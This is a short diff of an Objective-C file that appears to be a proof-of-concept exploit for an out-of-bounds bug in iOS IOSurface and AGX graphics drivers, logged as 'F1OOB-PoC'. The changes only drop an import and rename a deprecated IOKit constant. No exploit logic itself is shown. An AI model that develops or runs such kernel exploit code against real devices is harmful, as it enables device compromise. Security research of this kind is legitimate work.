@@ -44,7 +44,6 @@
 #import <string.h>
 #import <dlfcn.h>
 #import <mach/mach.h>
-#import <mach/mach_vm.h>
 #import <mach/vm_region.h>
 
 static void L(NSString *fmt, ...);
@@ -333,7 +332,7 @@ static uint64_t agx_map(uint32_t sid, uint64_t *span, io_connect_t *out_ac) {
         "AGXAcceleratorG16P",
     };
     for (size_t ai = 0; ai < sizeof(agx_names)/sizeof(agx_names[0]); ai++) {
-        agx = IOServiceGetMatchingService(kIOMasterPortDefault,
+        agx = IOServiceGetMatchingService(kIOMainPortDefault,
                                           IOServiceMatching(agx_names[ai]));
         if (agx) {
             L(@"[AGX] service=%s", agx_names[ai]);
@@ -709,7 +708,7 @@ static void run(void) {
     L(@"=== F1OOB-PoC start ===");
     L(@"device=%s version=%s", un.machine, un.version);
 
-    io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
                                                    IOServiceMatching("IOSurfaceRoot"));
     if (!svc) { L(@"[F1] no IOSurfaceRoot"); return; }
     io_connect_t conn = 0;
